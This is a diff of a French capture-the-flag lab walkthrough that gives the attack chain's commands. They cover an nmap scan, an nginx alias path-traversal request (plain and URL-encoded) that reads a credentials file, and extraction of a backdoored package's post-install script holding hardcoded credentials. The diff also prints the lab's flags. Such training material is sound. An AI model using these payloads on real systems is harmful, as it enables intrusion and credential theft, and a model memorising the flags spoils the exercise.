@@ -8,7 +8,8 @@ make shell-attacker
 cd /opt/attack
 ```
 
-Les scripts automatises correspondants sont dans `attack/`. Pour tout enchainer : `make attack`.
+Les scripts automatises correspondants sont dans `attack/`. Pour tout enchainer : `make attack`
+(echoue si l'un des trois flags n'est pas obtenu).
 
 ![Chaine d'attaque](schemas/out/chaine-attaque.png)
 
@@ -22,7 +23,7 @@ nmap -sV -p- --open 10.10.100.10 10.10.100.20
 ```
 
 Resultat attendu : le serveur web (80/tcp) et le bastion SSH (22/tcp) sont decouverts dans la DMZ.
-Ce balayage genere un pic de connexions et de reponses 404, visible dans Grafana.
+Ce balayage genere un pic de flux rejetes par VyOS et de reponses 4xx, visible dans Grafana.
 
 ## Etape 2 - Exploration du service web
 
@@ -50,13 +51,16 @@ Script : `attack/03_exploit_web.sh`
 curl -s "http://10.10.100.10/files../secret/creds.txt"
 ```
 
-Le fichier contient le **flag 1** et les identifiants du bastion :
+Le fichier contient le **flag 1** et le compte du bastion, mais plus son mot de passe :
 
 ```
 flag{gl4ce_alias_tr4versal_dmz}
 user     : deploy
-password : S3rv1ceD3ploy2026
+password : retire de ce fichier, il est desormais embarque dans le paquet
+           apt-helper du depot /repo/ (script de post-installation)
 ```
+
+La variante encodee `/files%2e%2e/secret/creds.txt` fonctionne aussi (nginx decode l'URI).
 
 ### 3b. Analyse du paquet backdoore
 
@@ -66,8 +70,15 @@ dpkg-deb -e apt-helper.deb ./control
 cat ./control/postinst
 ```
 
-Le script `postinst` confirme les identifiants fuites (compromission de chaine
-d'approvisionnement). Les deux chemins (3a et 3b) menent aux memes identifiants.
+Le script `postinst` contient les identifiants en dur (compromission de chaine
+d'approvisionnement) :
+
+```
+DEPLOY_USER="deploy"
+DEPLOY_PASS="S3rv1ceD3ploy2026"
+```
+
+Le script `03_exploit_web.sh` les extrait et les transmet a l'etape 4 via `/tmp/ctf-attack.env`.
 
 ## Etape 4 - Acces au bastion et elevation de privileges
 
@@ -109,5 +120,5 @@ flag{guerrier_r00t_sud0_sans_mdp}
 | Flag | Valeur | Obtention |
 |------|--------|-----------|
 | 1 | `flag{gl4ce_alias_tr4versal_dmz}` | path traversal nginx |
-| 2 | `flag{feu_ssh_creds_fuit3es}` | SSH avec identifiants fuites |
+| 2 | `flag{feu_ssh_creds_fuit3es}` | SSH avec les identifiants du paquet |
 | 3 | `flag{guerrier_r00t_sud0_sans_mdp}` | privesc sudo find |
